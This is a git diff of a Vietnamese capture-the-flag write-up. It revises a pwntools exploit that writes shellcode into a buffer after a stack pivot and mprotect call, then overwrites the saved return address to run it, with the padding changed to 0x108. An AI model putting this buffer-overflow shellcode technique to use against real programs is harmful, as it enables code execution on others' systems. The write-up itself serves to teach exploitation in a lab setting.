@@ -1055,7 +1055,8 @@ Sau khi chạy `mprotect`,  thì phân vùng binary `0x401000` trở đi đã c�
 
 <img width="652" height="442" alt="image" src="https://github.com/user-attachments/assets/875403d3-46da-41a4-9592-3547e79d1b56" />
 
-Sau khi stack pivot thì rbp cùng các biến cục bộ được chuyển tới binary. Vì thế `sys_read` cũng nhập biến buf trong binary.
+Sau khi stack pivot thì rbp cùng các biến cục bộ được chuyển tới binary. Bây giờ nhập shellcode vào buf rồi ghi đè buf vào saved rip để chạy shellcode.
+
 
 ```py
 payload=asm('''
@@ -1068,8 +1069,7 @@ payload=asm('''
 	xor rdx, rdx
 	syscall
 	''', arch='amd64')
-payload=payload.ljust(0x100,b'a')
-payload+=p64(pos+0x100)
+payload=payload.ljust(0x108,b'a')
 payload+=p64(pos)
 
 p.recvuntil(b'\x00')
